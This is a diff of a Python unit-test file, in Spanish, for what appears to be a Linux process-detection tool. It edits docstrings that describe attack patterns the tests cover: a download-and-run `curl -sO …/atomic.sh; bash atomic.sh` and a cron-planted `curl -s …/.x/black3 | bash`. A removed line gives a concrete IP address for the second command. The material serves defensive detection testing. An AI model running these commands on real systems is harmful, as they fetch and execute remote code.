@@ -84,7 +84,7 @@ class WritableScript(unittest.TestCase):
 
 
 class FreshScript(unittest.TestCase):
-    """B101 (ATT&CK en Hetzner, «Linux Download File and Run»): `curl -sO …/atomic.sh; bash atomic.sh` desde un
+    """B101 (ATT&CK, «Linux Download File and Run»): `curl -sO …/atomic.sh; bash atomic.sh` desde un
     servicio, fuera de /tmp, no se veía. Un script recién escrito que ningún paquete instaló se juzga igual."""
 
     def setUp(self):
@@ -434,7 +434,7 @@ class UrgentExec(unittest.TestCase):
 
 
 class CronPipedDownload(unittest.TestCase):
-    """Señuelo HTV-FS01: el bot dejó en el crontab de la cuenta asaltada `curl -s 195.24.237.240/.x/black3 | bash`."""
+    """Servidor de pruebas: el bot dejó en el crontab de la cuenta asaltada `curl -s <IP>/.x/black3 | bash`."""
 
     def setUp(self):
         p = mock.patch.object(procring, "package_manager", lambda pid: False)
